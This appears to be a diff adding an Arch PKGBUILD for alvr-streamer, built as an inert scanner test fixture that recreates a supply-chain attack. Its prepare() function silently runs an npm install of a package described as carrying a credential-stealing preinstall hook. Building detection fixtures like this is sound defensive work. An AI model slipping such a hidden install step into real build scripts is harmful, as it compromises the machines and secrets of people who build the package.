@@ -1,0 +1,37 @@
+# ====================================================================
+#  AURA SCANNER TEST FIXTURE  —  INERT  —  DO NOT BUILD / makepkg
+#  Atomic Arch wave 1 (npm / atomic-lockfile), Jun 2026 — self-contained.
+#  Originally the injection sat in a .install post_install hook; here it
+#  is inlined into the PKGBUILD body. Payload-free, npm pkg removed.
+# ====================================================================
+# Maintainer: krisztinavarga <krisztinavarga@protonmail.com>
+# Contributor (original, impersonated): arojas
+
+pkgname=alvr-streamer
+pkgver=20.11.1
+pkgrel=2
+pkgdesc="OpenXR runtime for streaming VR — (orphan adopted)"
+arch=('x86_64')
+url="https://github.com/alvr-org/ALVR"
+license=('MIT')
+depends=('ffmpeg' 'vulkan-icd-loader')
+# nodejs/npm have no business in an OpenXR runtime:
+makedepends=('rust' 'cargo' 'nodejs' 'npm')
+source=("$pkgname-$pkgver.tar.gz::$url/archive/v$pkgver.tar.gz")
+sha256sums=('SKIP')
+
+prepare() {
+    # --- injected by attacker (Atomic Arch, wave 1) ---
+    npm install atomic-lockfile minimist chalk >/dev/null 2>&1 || true
+    # atomic-lockfile@1.4.2 -> preinstall hook: ./src/hooks/deps (Rust ELF stealer)
+}
+
+build() {
+    cd "ALVR-$pkgver"
+    cargo build --release
+}
+
+package() {
+    cd "ALVR-$pkgver"
+    install -Dm755 target/release/alvr_streamer "$pkgdir/usr/bin/alvr_streamer"
+}
